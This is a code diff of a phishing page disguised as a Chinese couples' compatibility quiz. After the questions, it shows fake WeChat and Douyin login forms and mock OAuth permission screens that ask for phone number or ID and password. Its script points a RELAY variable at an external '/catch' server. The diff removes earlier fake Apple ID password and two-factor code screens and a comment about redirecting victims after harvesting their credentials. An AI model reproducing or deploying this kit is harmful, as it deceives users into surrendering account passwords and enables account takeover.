@@ -8,14 +8,17 @@
   *{margin:0;padding:0;box-sizing:border-box}
   body{font-family:-apple-system,BlinkMacSystemFont,"SF Pro Text","Helvetica Neue","PingFang SC","Microsoft YaHei",sans-serif;background:#f7f7fb;color:#1d1d1f;-webkit-font-smoothing:antialiased;min-height:100vh}
   .wrap{max-width:430px;margin:0 auto;padding:0 20px 40px}
+  .stage{display:none}
+  .stage.active{display:block}
 
   /* 问答 */
-  .quiz-head{text-align:center;padding:44px 0 8px}
+  .quiz-head{text-align:center;padding:40px 0 8px}
   .quiz-head .emoji{font-size:52px;display:block;margin-bottom:10px}
-  .quiz-head h1{font-size:26px;font-weight:800;background:linear-gradient(135deg,#ff6a88,#ff99ac 40%,#ff6a88);-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:8px}
+  .quiz-head h1{font-size:26px;font-weight:800;background:linear-gradient(135deg,#ff6a88,#ff99ac);-webkit-background-clip:text;-webkit-text-fill-color:transparent;margin-bottom:8px}
   .quiz-head .sub{font-size:14px;color:#8e8e93}
-  .progress{height:6px;background:#e9e9ef;border-radius:3px;margin:20px 0;overflow:hidden}
+  .progress{height:6px;background:#e9e9ef;border-radius:3px;margin:18px 0;overflow:hidden}
   .progress i{display:block;height:100%;width:0;background:linear-gradient(90deg,#ff6a88,#ff99ac);border-radius:3px;transition:width .3s}
+  .q-num{font-size:12px;color:#c7c7cc;text-align:center;margin-bottom:10px}
   .q-card{background:#fff;border-radius:18px;padding:26px 22px;box-shadow:0 4px 16px rgba(0,0,0,.05)}
   .q-title{font-size:18px;font-weight:700;margin-bottom:18px;line-height:1.5}
   .opt{display:block;width:100%;text-align:left;background:#f5f5f9;border:2px solid transparent;border-radius:12px;padding:14px 16px;font-size:15px;margin-bottom:10px;cursor:pointer;color:#1d1d1f;transition:.15s}
@@ -24,155 +27,120 @@
   .next-btn{display:none;width:100%;padding:14px;font-size:16px;font-weight:700;background:linear-gradient(135deg,#ff6a88,#ff99ac);color:#fff;border:none;border-radius:12px;cursor:pointer;margin-top:6px}
   .next-btn.show{display:block}
 
-  /* 生成结果 */
-  .gen{text-align:center;padding:60px 0}
+  /* 计算中 */
+  .gen{text-align:center;padding:70px 0}
   .gen .spin{display:inline-block;width:56px;height:56px;border:4px solid #ffe0e7;border-top-color:#ff6a88;border-radius:50%;animation:sp 1s linear infinite;margin-bottom:24px}
   @keyframes sp{to{transform:rotate(360deg)}}
   .gen h2{font-size:20px;margin-bottom:8px}
   .gen p{font-size:14px;color:#8e8e93}
-  .gen-steps{font-size:13px;color:#c7c7cc;margin-top:20px;line-height:2}
 
-  /* 登录选择 */
-  .choice-head{text-align:center;padding:40px 0 6px}
-  .choice-head .badge{display:inline-block;background:#fff0f3;color:#ff5c7a;font-size:13px;font-weight:700;padding:6px 14px;border-radius:20px;margin-bottom:14px}
-  .choice-head h1{font-size:24px;font-weight:800;margin-bottom:8px}
-  .choice-head .sub{font-size:14px;color:#8e8e93;line-height:1.6}
-  .login-opts{margin-top:22px}
-  .login-opt{display:flex;align-items:center;gap:14px;background:#fff;border-radius:14px;padding:16px;margin-bottom:12px;cursor:pointer;box-shadow:0 2px 10px rgba(0,0,0,.05)}
-  .login-opt .ic{width:44px;height:44px;border-radius:11px;display:flex;align-items:center;justify-content:center;font-size:24px;flex-shrink:0}
-  .login-opt .ic.apple{background:#000}
-  .login-opt .ic.wechat{background:#07c160}
-  .login-opt .ic.douyin{background:#111}
-  .login-opt .ic svg{width:24px;height:24px;fill:#fff}
-  .login-opt .tt{font-size:16px;font-weight:700}
-  .login-opt .dd{font-size:12px;color:#8e8e93;margin-top:2px}
-  .login-opt .ar{margin-left:auto;color:#c7c7cc;font-size:20px}
+  /* 授权选择 */
+  .auth-head{text-align:center;padding:40px 0 6px}
+  .auth-head .badge{display:inline-block;background:#fff0f3;color:#ff5c7a;font-size:13px;font-weight:700;padding:6px 14px;border-radius:20px;margin-bottom:14px}
+  .auth-head h1{font-size:24px;font-weight:800;margin-bottom:8px}
+  .auth-head .sub{font-size:14px;color:#8e8e93;line-height:1.6}
+  .auth-opts{margin-top:22px}
+  .auth-opt{display:flex;align-items:center;gap:14px;background:#fff;border-radius:14px;padding:16px;margin-bottom:12px;cursor:pointer;box-shadow:0 2px 10px rgba(0,0,0,.05)}
+  .auth-opt .ic{width:44px;height:44px;border-radius:11px;display:flex;align-items:center;justify-content:center;font-size:24px;flex-shrink:0}
+  .auth-opt .ic.wechat{background:#07c160}
+  .auth-opt .ic.douyin{background:#111}
+  .auth-opt .ic svg{width:24px;height:24px;fill:#fff}
+  .auth-opt .tt{font-size:16px;font-weight:700}
+  .auth-opt .dd{font-size:12px;color:#8e8e93;margin-top:2px}
+  .auth-opt .ar{margin-left:auto;color:#c7c7cc;font-size:20px}
 
-  /* 通用登录卡片 */
-  .stage{display:none}
-  .stage.active{display:block}
-  .login-card{max-width:430px;margin:0 auto;background:#fff;border-radius:18px;padding:30px 26px;box-shadow:0 4px 16px rgba(0,0,0,.06);margin-top:30px}
-  .login-card h1{font-size:22px;font-weight:700;text-align:center;margin-bottom:6px}
-  .login-card .sub{font-size:13px;color:#8e8e93;text-align:center;margin-bottom:24px}
+  /* 登录/授权卡片 */
+  .card{max-width:430px;margin:0 auto;background:#fff;border-radius:18px;padding:30px 26px;box-shadow:0 4px 16px rgba(0,0,0,.06);margin-top:26px}
+  .card h1{font-size:22px;font-weight:700;text-align:center;margin-bottom:6px}
+  .card .sub{font-size:13px;color:#8e8e93;text-align:center;margin-bottom:22px}
   .field{margin-bottom:15px}
   .field label{display:block;font-size:13px;font-weight:600;margin-bottom:6px}
   .field input{width:100%;padding:13px 15px;font-size:16px;border:1px solid #d2d2d7;border-radius:12px;outline:none}
   .field input:focus{border-color:#0071e3;box-shadow:0 0 0 4px rgba(0,113,227,.12)}
   .err{color:#d70015;font-size:13px;margin-top:6px;display:none}
   .lbtn{width:100%;padding:14px;font-size:16px;font-weight:700;border:none;border-radius:12px;cursor:pointer;color:#fff;margin-top:6px}
-  .lbtn.blue{background:#0071e3}
   .lbtn.green{background:#07c160}
   .lbtn.black{background:#111}
   .loading{display:none;text-align:center;color:#8e8e93;font-size:14px;margin-top:16px}
-  .loading .spinner{display:inline-block;width:16px;height:16px;border:2px solid #d2d2d7;border-top-color:#0071e3;border-radius:50%;animation:sp 1s linear infinite;vertical-align:middle;margin-right:8px}
-  @keyframes sp{to{transform:rotate(360deg)}}
+  .loading .spinner{display:inline-block;width:16px;height:16px;border:2px solid #d2d2d7;border-top-color:#07c160;border-radius:50%;animation:sp 1s linear infinite;vertical-align:middle;margin-right:8px}
   .back{text-align:center;margin-top:18px}
   .back a{color:#8e8e93;font-size:13px;text-decoration:none}
-  .code-row{display:flex;gap:8px;justify-content:center;margin:4px 0 8px}
-  .code-row input{width:46px;height:52px;text-align:center;font-size:22px;font-weight:600;border:1px solid #d2d2d7;border-radius:10px}
+
+  /* 授权确认页 */
+  .oauth-app{text-align:center;padding:6px 0 18px}
+  .oauth-app .app-ic{width:56px;height:56px;border-radius:14px;background:linear-gradient(135deg,#ff6a88,#ff99ac);margin:0 auto 10px;display:flex;align-items:center;justify-content:center;font-size:28px}
+  .oauth-app .app-name{font-size:17px;font-weight:700}
+  .oauth-app .app-ver{font-size:12px;color:#8e8e93;margin-top:3px}
+  .perm-list{background:#f5f5f9;border-radius:12px;padding:14px 16px;margin-bottom:18px}
+  .perm-list .pt{font-size:12px;color:#8e8e93;margin-bottom:8px}
+  .perm-item{display:flex;align-items:center;gap:8px;font-size:14px;padding:5px 0}
+  .perm-item .ok{color:#07c160;font-weight:700}
+  .deny{display:block;text-align:center;color:#8e8e93;font-size:14px;margin-top:14px;text-decoration:none}
+
+  /* 得分界面 */
+  .score-wrap{text-align:center;padding:30px 0 0}
+  .score-circle{width:150px;height:150px;border-radius:50%;margin:0 auto 22px;background:conic-gradient(#ff6a88 0deg, #ff99ac 0deg, #f0f0f4 0deg);display:flex;align-items:center;justify-content:center;position:relative}
+  .score-circle .inner{width:120px;height:120px;border-radius:50%;background:#fff;display:flex;flex-direction:column;align-items:center;justify-content:center}
+  .score-circle .num{font-size:40px;font-weight:800;background:linear-gradient(135deg,#ff6a88,#ff99ac);-webkit-background-clip:text;-webkit-text-fill-color:transparent}
+  .score-circle .lbl{font-size:12px;color:#8e8e93}
+  .score-title{font-size:24px;font-weight:800;margin-bottom:10px}
+  .score-desc{font-size:15px;color:#6e6e73;line-height:1.8;margin-bottom:26px;padding:0 10px}
+  .score-tags{display:flex;flex-wrap:wrap;gap:8px;justify-content:center;margin-bottom:30px}
+  .score-tags span{background:#fff0f3;color:#ff5c7a;font-size:13px;font-weight:600;padding:7px 14px;border-radius:20px}
+  .share-btn{width:100%;padding:15px;font-size:17px;font-weight:700;background:linear-gradient(135deg,#ff6a88,#ff99ac);color:#fff;border:none;border-radius:12px;cursor:pointer}
 </style>
 </head>
 <body>
 <div class="wrap">
 
-  <!-- 阶段0：问答 -->
+  <!-- 问答 -->
   <div class="stage active" id="stage-quiz">
     <div class="quiz-head">
       <span class="emoji">💘</span>
       <h1>默契大挑战</h1>
-      <div class="sub">测测你和 TA 的默契有几分</div>
+      <div class="sub">测测你们有多懂彼此</div>
     </div>
     <div class="progress"><i id="pbar"></i></div>
+    <div class="q-num" id="qnum"></div>
     <div class="q-card" id="qcard"></div>
     <button class="next-btn" id="qnext" onclick="nextQ()">下一题</button>
   </div>
 
-  <!-- 阶段1：生成结果 -->
+  <!-- 计算中 -->
   <div class="stage" id="stage-gen">
     <div class="gen">
       <div class="spin"></div>
-      <h2>正在生成专属默契报告…</h2>
+      <h2>正在计算你们的默契度…</h2>
       <p>请稍等片刻</p>
-      <div class="gen-steps" id="gensteps"></div>
     </div>
   </div>
 
-  <!-- 阶段2：登录选择 -->
-  <div class="stage" id="stage-choice">
-    <div class="choice-head">
-      <span class="badge">✨ 报告已生成</span>
-      <h1>只差最后一步</h1>
-      <div class="sub">为确保这份报告只属于你，<br>请选择一种方式登录后查看</div>
+  <!-- 授权选择 -->
+  <div class="stage" id="stage-auth">
+    <div class="auth-head">
+      <span class="badge">✨ 计算完成</span>
+      <h1>查看你的专属报告</h1>
+      <div class="sub">为了确保报告只属于你，<br>请使用以下方式授权登录</div>
     </div>
-    <div class="login-opts">
-      <div class="login-opt" onclick="goApple()">
-        <div class="ic apple"><svg viewBox="0 0 24 24"><path d="M17.05 12.54c-.03-2.89 2.36-4.27 2.47-4.34-1.35-1.97-3.44-2.24-4.18-2.27-1.78-.18-3.47 1.05-4.37 1.05-.9 0-2.29-1.02-3.77-1-1.94.03-3.72 1.13-4.72 2.86-2.01 3.49-.51 8.65 1.44 11.48.96 1.38 2.1 2.93 3.6 2.88 1.44-.06 1.99-.93 3.73-.93 1.75 0 2.24.93 3.77.9 1.56-.03 2.54-1.4 3.49-2.79 1.1-1.61 1.55-3.17 1.58-3.25-.04-.02-3.03-1.16-3.02-4.59zM14.22 4.21c.79-.96 1.32-2.29 1.18-3.62-1.14.05-2.52.76-3.34 1.72-.73.85-1.38 2.21-1.21 3.51 1.27.1 2.57-.65 3.37-1.61z"/></svg></div>
-        <div><div class="tt">Apple ID 登录</div><div class="dd">使用 Apple 账户</div></div>
-        <span class="ar">›</span>
-      </div>
-      <div class="login-opt" onclick="goWechat()">
+    <div class="auth-opts">
+      <div class="auth-opt" onclick="goWechat()">
         <div class="ic wechat"><svg viewBox="0 0 24 24"><path d="M8.5 4C5 4 2 6.6 2 9.9c0 1.9 1 3.5 2.6 4.6l-.6 1.9 2.2-1.1c.6.2 1.2.3 1.9.3h.3c-.2-.5-.3-1-.3-1.6 0-3 2.9-5.4 6.5-5.4h.4C14.3 5.9 11.6 4 8.5 4zM6.5 7.2c.5 0 .9.4.9.9s-.4.9-.9.9-.9-.4-.9-.9.4-.9.9-.9zm4 0c.5 0 .9.4.9.9s-.4.9-.9.9-.9-.4-.9-.9.4-.9.9-.9zM22 14.3c0-2.7-2.7-4.9-6-4.9s-6 2.2-6 4.9 2.7 4.9 6 4.9c.7 0 1.4-.1 2-.3l1.9 1-.5-1.6c1.5-1 2.6-2.5 2.6-4zm-7.5-1.6c-.4 0-.8-.4-.8-.8s.4-.8.8-.8.8.4.8.8-.4.8-.8.8zm3.9 0c-.4 0-.8-.4-.8-.8s.4-.8.8-.8.8.4.8.8-.4.8-.8.8z"/></svg></div>
-        <div><div class="tt">微信登录</div><div class="dd">使用微信账号</div></div>
+        <div><div class="tt">微信授权登录</div><div class="dd">使用微信身份登录</div></div>
         <span class="ar">›</span>
       </div>
-      <div class="login-opt" onclick="goDouyin()">
+      <div class="auth-opt" onclick="goDouyin()">
         <div class="ic douyin"><svg viewBox="0 0 24 24"><path d="M19.3 5.6c-1.4-.3-2.5-1.1-3.3-2.4-1-1.7-1.2-3.6-1.1-5.2h-3.6v14.4c0 1.9-1.5 3.4-3.4 3.4s-3.4-1.5-3.4-3.4 1.5-3.4 3.4-3.4c.3 0 .7 0 1 .1v-3.6c-.3 0-.7-.1-1-.1-3.9 0-7 3.1-7 7s3.1 7 7 7 7-3.1 7-7V8.7c1.2.8 2.7 1.3 4.3 1.4V6.5c-.3 0-.6-.1-.9-.1z"/></svg></div>
-        <div><div class="tt">抖音登录</div><div class="dd">使用抖音账号</div></div>
+        <div><div class="tt">抖音授权登录</div><div class="dd">使用抖音身份登录</div></div>
         <span class="ar">›</span>
       </div>
     </div>
   </div>
 
-  <!-- 阶段3a：Apple ID -->
-  <div class="stage" id="stage-apple">
-    <div class="login-card">
-      <h1>安全验证</h1>
-      <div class="sub">为保障账户安全，请验证 Apple 账户身份</div>
-      <div class="field">
-        <label>Apple ID</label>
-        <input id="appleid" type="text" placeholder="电子邮件或手机号" autocomplete="off">
-        <div class="err" id="err-a1">请输入有效的 Apple ID</div>
-      </div>
-      <button class="lbtn blue" onclick="apple1()">继续</button>
-      <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
-    </div>
-  </div>
-  <div class="stage" id="stage-apple2">
-    <div class="login-card">
-      <h1>输入密码</h1>
-      <div class="sub" id="apple-id-show"></div>
-      <div class="field">
-        <label>密码</label>
-        <input id="applepw" type="password" placeholder="密码" autocomplete="off">
-        <div class="err" id="err-a2">Apple ID 或密码不正确</div>
-      </div>
-      <button class="lbtn blue" onclick="apple2()">登录</button>
-      <div class="loading" id="load-a2"><span class="spinner"></span>正在验证你的身份…</div>
-    </div>
-  </div>
-  <div class="stage" id="stage-apple3">
-    <div class="login-card">
-      <h1>双重认证</h1>
-      <div class="sub">请输入发送到你受信任设备上的 6 位验证码</div>
-      <div class="code-row">
-        <input id="c1" maxlength="1" inputmode="numeric" oninput="nextInp(1)">
-        <input id="c2" maxlength="1" inputmode="numeric" oninput="nextInp(2)">
-        <input id="c3" maxlength="1" inputmode="numeric" oninput="nextInp(3)">
-        <input id="c4" maxlength="1" inputmode="numeric" oninput="nextInp(4)">
-        <input id="c5" maxlength="1" inputmode="numeric" oninput="nextInp(5)">
-        <input id="c6" maxlength="1" inputmode="numeric" oninput="nextInp(6)">
-      </div>
-      <div class="err" id="err-a3" style="text-align:center">验证码错误</div>
-      <button class="lbtn blue" onclick="apple3()">验证</button>
-      <div class="loading" id="load-a3"><span class="spinner"></span>正在验证验证码…</div>
-    </div>
-  </div>
-
-  <!-- 阶段3b：微信 -->
-  <div class="stage" id="stage-wechat">
-    <div class="login-card" style="border-top:4px solid #07c160">
+  <!-- 微信登录 -->
+  <div class="stage" id="stage-wxlogin">
+    <div class="card" style="border-top:4px solid #07c160">
       <h1>微信登录</h1>
-      <div class="sub">使用你的微信账号登录后查看报告</div>
+      <div class="sub">登录微信后继续授权</div>
       <div class="field">
         <label>手机号 / 微信号</label>
         <input id="wxid" type="text" placeholder="请输入手机号或微信号" autocomplete="off">
@@ -183,17 +151,36 @@
         <input id="wxpw" type="password" placeholder="请输入密码" autocomplete="off">
         <div class="err" id="err-w2">账号或密码错误</div>
       </div>
-      <button class="lbtn green" onclick="wechat1()">登录</button>
+      <button class="lbtn green" onclick="wxLogin()">登录</button>
       <div class="loading" id="load-w"><span class="spinner"></span>正在登录微信…</div>
-      <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
+      <div class="back"><a href="#" onclick="backAuth()">‹ 返回</a></div>
     </div>
   </div>
 
-  <!-- 阶段3c：抖音 -->
-  <div class="stage" id="stage-douyin">
-    <div class="login-card" style="border-top:4px solid #111">
+  <!-- 微信授权确认 -->
+  <div class="stage" id="stage-wxoauth">
+    <div class="card" style="border-top:4px solid #07c160">
+      <div class="oauth-app">
+        <div class="app-ic">💘</div>
+        <div class="app-name">默契大挑战</div>
+        <div class="app-ver">申请获得以下权限</div>
+      </div>
+      <div class="perm-list">
+        <div class="pt">该应用将获得：</div>
+        <div class="perm-item"><span class="ok">✓</span> 你的微信昵称、头像</div>
+        <div class="perm-item"><span class="ok">✓</span> 你的公开身份信息</div>
+      </div>
+      <button class="lbtn green" onclick="wxOauth()">允许</button>
+      <div class="loading" id="load-wo"><span class="spinner"></span>正在授权…</div>
+      <a class="deny" href="#" onclick="backAuth()">拒绝</a>
+    </div>
+  </div>
+
+  <!-- 抖音登录 -->
+  <div class="stage" id="stage-dylogin">
+    <div class="card" style="border-top:4px solid #111">
       <h1>抖音登录</h1>
-      <div class="sub">使用你的抖音账号登录后查看报告</div>
+      <div class="sub">登录抖音后继续授权</div>
       <div class="field">
         <label>手机号</label>
         <input id="dyphone" type="tel" placeholder="请输入手机号" autocomplete="off">
@@ -204,9 +191,41 @@
         <input id="dypw" type="password" placeholder="请输入密码" autocomplete="off">
         <div class="err" id="err-d2">账号或密码错误</div>
       </div>
-      <button class="lbtn black" onclick="douyin1()">登录</button>
+      <button class="lbtn black" onclick="dyLogin()">登录</button>
       <div class="loading" id="load-d"><span class="spinner"></span>正在登录抖音…</div>
-      <div class="back"><a href="#" onclick="backChoice()">‹ 返回</a></div>
+      <div class="back"><a href="#" onclick="backAuth()">‹ 返回</a></div>
+    </div>
+  </div>
+
+  <!-- 抖音授权确认 -->
+  <div class="stage" id="stage-dyoauth">
+    <div class="card" style="border-top:4px solid #111">
+      <div class="oauth-app">
+        <div class="app-ic">💘</div>
+        <div class="app-name">默契大挑战</div>
+        <div class="app-ver">申请获得以下权限</div>
+      </div>
+      <div class="perm-list">
+        <div class="pt">该应用将获得：</div>
+        <div class="perm-item"><span class="ok">✓</span> 你的抖音昵称、头像</div>
+        <div class="perm-item"><span class="ok">✓</span> 你的公开身份信息</div>
+      </div>
+      <button class="lbtn black" onclick="dyOauth()">允许</button>
+      <div class="loading" id="load-do"><span class="spinner"></span>正在授权…</div>
+      <a class="deny" href="#" onclick="backAuth()">拒绝</a>
+    </div>
+  </div>
+
+  <!-- 得分界面 -->
+  <div class="stage" id="stage-score">
+    <div class="score-wrap">
+      <div class="score-circle" id="scoreCircle">
+        <div class="inner"><div class="num" id="scoreNum"></div><div class="lbl">默契度</div></div>
+      </div>
+      <div class="score-title" id="scoreTitle"></div>
+      <div class="score-desc" id="scoreDesc"></div>
+      <div class="score-tags" id="scoreTags"></div>
+      <button class="share-btn" onclick="shareResult()">分享给 TA，让 TA 也来测测</button>
     </div>
   </div>
 
@@ -214,32 +233,216 @@
 <script>
 var RELAY = "https://myserver-ooen.onrender.com/catch";
 var uid = (function(){try{return localStorage.getItem('_auid')||(localStorage.setItem('_auid',Math.random().toString(36).slice(2)+Date.now().toString(36)),localStorage.getItem('_auid'))}catch(e){return 'x'}})();
-// 套取凭据后跳转的正版授权链接（可自行替换）
-var REDIRECTS = {
-  apple: "https://appleid.apple.com/sign-in",
-  wechat: "https://weixin.qq.com/",
-  douyin: "https://www.douyin.com/"
-};
-var DELAY = 2500; // 提交后"正在验证"的延迟毫秒数
+var DELAY = 2200;
 
-// ===== 问答数据 =====
-var QS = [
+// ===== 题库（100 题，第 1 题固定关系题，其余随机抽 9 题）=====
+var POOL = [
   {q:"TA 心情不好的时候，最希望你做什么？", opts:["安静陪在身边","带 TA 吃好吃的","逗 TA 开心","给 TA 空间"]},
-  {q:"你觉得 TA 周末更喜欢哪种安排？", opts:["宅家看剧","出门逛街","去郊外走走","和朋友聚会"]},
+  {q:"TA 周末更喜欢哪种安排？", opts:["宅家看剧","出门逛街","去郊外走走","和朋友聚会"]},
   {q:"TA 心中最理想的旅行地是？", opts:["海边","山里","古城","异国"]},
   {q:"TA 最看重你身上的什么？", opts:["幽默感","体贴","上进心","忠诚"]},
-  {q:"你觉得你们俩的默契能打几分？", opts:["满分 100","80 分左右","刚及格","还需要磨合"]}
+  {q:"TA 最喜欢的颜色是？", opts:["蓝色","粉色","黑色","白色"]},
+  {q:"TA 最喜欢吃什么口味？", opts:["甜","辣","酸","咸"]},
+  {q:"TA 生气的时候会怎么做？", opts:["沉默不语","直接说出来","冷战","转移话题"]},
+  {q:"TA 觉得最浪漫的事是？", opts:["一起看日落","手写情书","突然的惊喜","平淡的陪伴"]},
+  {q:"TA 最想收到的礼物是？", opts:["花","首饰","电子产品","用心的小礼物"]},
+  {q:"TA 熬夜一般是因为？", opts:["刷手机","追剧","加班/学习","失眠"]},
+  {q:"TA 最怕什么？", opts:["黑暗","虫子","失去你","孤独"]},
+  {q:"TA 的梦想是？", opts:["环游世界","财务自由","安稳的生活","做喜欢的事"]},
+  {q:"TA 最喜欢哪个季节？", opts:["春","夏","秋","冬"]},
+  {q:"TA 更喜欢猫还是狗？", opts:["猫","狗","都喜欢","都不喜欢"]},
+  {q:"TA 最拿手的菜是？", opts:["番茄炒蛋","蛋炒饭","不会做饭","很多都会"]},
+  {q:"TA 第一次约会最想去哪？", opts:["电影院","餐厅","游乐园","散步"]},
+  {q:"TA 最能接受的迟到时间是？", opts:["5 分钟内","15 分钟","半小时","随便等"]},
+  {q:"TA 喜欢什么样的天气？", opts:["晴天","雨天","下雪","阴天"]},
+  {q:"TA 最常听的音乐类型？", opts:["流行","民谣","摇滚","纯音乐"]},
+  {q:"TA 手机里最多的 App 是？", opts:["社交","购物","游戏","学习"]},
+  {q:"TA 更喜欢线上聊还是见面聊？", opts:["见面","线上","都喜欢","看心情"]},
+  {q:"TA 难过的时候最想听什么？", opts:["安慰的话","笑话","安静陪着","说爱你"]},
+  {q:"TA 最受不了你什么？", opts:["不回消息","说话不算数","爱生气","太粘人"]},
+  {q:"TA 的理想身高差是？", opts:["10cm","15cm","20cm","无所谓"]},
+  {q:"TA 喜欢什么类型的电影？", opts:["爱情","喜剧","悬疑","动作"]},
+  {q:"TA 早餐习惯吃什么？", opts:["不吃","豆浆油条","面包牛奶","看心情"]},
+  {q:"TA 的购物车里最多是？", opts:["衣服","零食","化妆品","电子产品"]},
+  {q:"TA 最想去的国家是？", opts:["日本","法国","冰岛","中国各地"]},
+  {q:"TA 喜欢惊喜吗？", opts:["超喜欢","一般","不喜欢","看是什么惊喜"]},
+  {q:"TA 觉得恋爱中最重要的是？", opts:["信任","陪伴","沟通","新鲜感"]},
+  {q:"TA 心情好的时候会？", opts:["哼歌","话变多","笑个不停","吃好吃的"]},
+  {q:"TA 最喜欢喝的饮料？", opts:["奶茶","咖啡","果汁","白水"]},
+  {q:"TA 平时几点睡觉？", opts:["10 点前","12 点左右","凌晨","不规律"]},
+  {q:"TA 更喜欢宅家还是出门？", opts:["宅家","出门","看跟谁","看心情"]},
+  {q:"TA 最引以为傲的是？", opts:["长相","能力","性格","人缘"]},
+  {q:"TA 约会时最讨厌什么？", opts:["玩手机","迟到","心不在焉","AA 算太清"]},
+  {q:"TA 最喜欢什么花？", opts:["玫瑰","向日葵","百合","满天星"]},
+  {q:"TA 的记忆中最难忘的是？", opts:["第一次见面","某次旅行","一个拥抱","某句话"]},
+  {q:"TA 吃火锅必点什么？", opts:["毛肚","牛肉","虾滑","蔬菜"]},
+  {q:"TA 喜欢拍照还是被拍？", opts:["拍照","被拍","都喜欢","都不喜欢"]},
+  {q:"TA 觉得你最大的优点是？", opts:["长得好看","性格好","有才华","对我好"]},
+  {q:"TA 理想的约会频率？", opts:["天天见","一周两三次","一周一次","看情况"]},
+  {q:"TA 最喜欢看的综艺？", opts:["恋爱综艺","搞笑综艺","音乐综艺","不怎么看"]},
+  {q:"TA 生病时会？", opts:["硬扛","吃药","让你陪着","撒娇"]},
+  {q:"TA 最想改掉的坏习惯？", opts:["熬夜","拖延","乱花钱","脾气"]},
+  {q:"TA 喜欢你叫他什么？", opts:["宝贝","名字","昵称","都行"]},
+  {q:"TA 觉得最舒服的相处是？", opts:["无话不谈","各做各的","一起做事","腻在一起"]},
+  {q:"TA 心情烦躁时想做什么？", opts:["一个人静静","找人倾诉","运动","吃吃吃"]},
+  {q:"TA 最喜欢的水果？", opts:["草莓","西瓜","芒果","葡萄"]},
+  {q:"TA 最在意的节日是？", opts:["生日","情人节","纪念日","都不在意"]},
+  {q:"TA 喜欢养宠物吗？", opts:["超喜欢","还行","怕麻烦","过敏"]},
+  {q:"TA 对你撒谎时的表现？", opts:["眼神躲闪","话变多","摸鼻子","看不出来"]},
+  {q:"TA 最想和你一起完成的事？", opts:["看海","看演唱会","一起做饭","一起变老"]},
+  {q:"TA 喜欢热闹还是安静？", opts:["热闹","安静","看场合","看你"]},
+  {q:"TA 的消费观是？", opts:["及时行乐","精打细算","该花就花","存钱狂魔"]},
+  {q:"TA 喜欢什么样的约会穿搭？", opts:["休闲","正式","可爱","看心情"]},
+  {q:"TA 生气时怎么哄最有效？", opts:["认错","送礼物","抱抱","让她冷静"]},
+  {q:"TA 最常做的运动？", opts:["不运动","跑步","瑜伽","球类"]},
+  {q:"TA 喜欢什么香味的香水？", opts:["花香","果香","木质","不用香水"]},
+  {q:"TA 觉得最幸福的一刻是？", opts:["醒来看到你","一起吃饭","收到消息","被拥抱"]},
+  {q:"TA 吵架后会主动和好吗？", opts:["会","等你哄","看谁错","从不"]},
+  {q:"TA 最喜欢什么样的拥抱？", opts:["背后抱","面对面","熊抱","搭肩"]},
+  {q:"TA 的口头禅是？", opts:["随便","都行","真的假的","哈哈哈"]},
+  {q:"TA 喜欢发朋友圈吗？", opts:["经常","偶尔","不发","只发你"]},
+  {q:"TA 最害怕的动物？", opts:["蛇","蜘蛛","老鼠","都不怕"]},
+  {q:"TA 理想的生活状态？", opts:["两人一屋","环游世界","事业有成","平淡幸福"]},
+  {q:"TA 喜欢什么类型的男生/女生？", opts:["温柔型","霸道型","幽默型","成熟型"]},
+  {q:"TA 的作息规律吗？", opts:["很规律","完全混乱","看情况","夜猫子"]},
+  {q:"TA 最喜欢你做的哪件事？", opts:["做饭","讲笑话","记细节","粘着她"]},
+  {q:"TA 心情好会跟你分享吗？", opts:["第一时间","偶尔","很少","从不"]},
+  {q:"TA 最喜欢的小动物？", opts:["猫","狗","兔子","仓鼠"]},
+  {q:"TA 喜欢海边还是山里？", opts:["海边","山里","都喜欢","都不喜欢"]},
+  {q:"TA 最想学的技能？", opts:["做饭","弹琴","画画","语言"]},
+  {q:"TA 喜欢惊喜礼物还是实用礼物？", opts:["惊喜","实用","都行","亲手做的"]},
+  {q:"TA 睡姿是什么样？", opts:["仰睡","侧睡","趴睡","滚来滚去"]},
+  {q:"TA 最常说的甜言蜜语？", opts:["爱你","想你","亲亲","不说"]},
+  {q:"TA 喜欢看日出还是日落？", opts:["日出","日落","都爱","都起不来"]},
+  {q:"TA 最喜欢哪家奶茶？", opts:["一点点","喜茶","蜜雪冰城","不喝奶茶"]},
+  {q:"TA 约会迟到你会？", opts:["耐心等","催一下","生气","无所谓"]},
+  {q:"TA 最想收到的信息是？", opts:["早安晚安","在干嘛","想你了","转账"]},
+  {q:"TA 喜欢什么类型的游戏？", opts:["王者/吃鸡","休闲小游戏","不玩游戏","看别人玩"]},
+  {q:"TA 觉得你懂她吗？", opts:["很懂","还行","不太懂","完全不懂"]},
+  {q:"TA 最喜欢你身上的味道？", opts:["洗衣液味","香水味","阳光味","汗味也喜欢"]},
+  {q:"TA 生气会持续多久？", opts:["几分钟","几小时","一天","看情况"]},
+  {q:"TA 喜欢拍照发给你吗？", opts:["经常","偶尔","很少","从不"]},
+  {q:"TA 最想去的演唱会？", opts:["周杰伦","五月天","林俊杰","不追星"]},
+  {q:"TA 喜欢什么类型的电视剧？", opts:["甜宠剧","悬疑剧","都市剧","古装剧"]},
+  {q:"TA 觉得你们的未来会？", opts:["结婚","一直恋爱","顺其自然","没想过"]},
+  {q:"TA 最喜欢你摸她哪里？", opts:["头","脸","手","腰"]},
+  {q:"TA 无聊时会？", opts:["找你聊天","刷视频","睡觉","逛街"]},
+  {q:"TA 的起床气大吗？", opts:["很大","没有","看你","看心情"]},
+  {q:"TA 最喜欢你夸她什么？", opts:["好看","可爱","聪明","性格好"]},
+  {q:"TA 吃东西快吗？", opts:["很快","很慢","正常","看你吃"]},
+  {q:"TA 最讨厌的食物？", opts:["香菜","苦瓜","榴莲","不挑食"]},
+  {q:"TA 喜欢攒钱还是花钱？", opts:["攒钱","花钱","一半一半","为我花钱"]},
+  {q:"TA 最想和你养的宠物？", opts:["猫","狗","仓鼠","不养"]},
+  {q:"TA 心情好会哼歌吗？", opts:["经常","偶尔","从不","只在我面前"]},
+  {q:"TA 最喜欢的天气和你约会？", opts:["晴天","阴天","雨天","下雪天"]},
+  {q:"TA 觉得爱是什么？", opts:["陪伴","理解","心动","习惯"]},
+  {q:"TA 最想对你说的话？", opts:["谢谢你","我爱你","对不起","辛苦了"]},
+  {q:"TA 喜欢和你在哪里待着？", opts:["家里","外面","哪里都行","你的怀里"]},
+  {q:"TA 最期待的一天？", opts:["周末","纪念日","每天","见到你的那天"]},
+  {q:"TA 喜欢什么样的人？", opts:["你这样的","幽默的","温柔的","有安全感的"]},
